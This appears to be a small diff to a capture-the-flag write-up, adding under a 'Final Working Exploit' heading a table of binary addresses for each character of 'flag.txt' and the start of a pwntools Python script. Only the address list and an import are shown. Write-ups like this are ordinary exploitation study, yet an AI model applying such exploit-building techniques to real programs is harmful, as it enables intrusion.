@@ -152,6 +152,19 @@ Removing `ZERO, 0` would be the solution.
 ---
 
 ## Step 4 — Final Working Exploit
+looking for pointers into "flag.txt" 
+I set a setup function for this purpose 
+
+```
+f -> 0x4003c4
+l -> 0x400239
+a -> 0x4003d6
+g -> 0x4003cf
+. -> 0x40024e
+t -> 0x400192
+x -> 0x400246
+t -> 0x400192
+```
 
 ```python
 from pwn import *
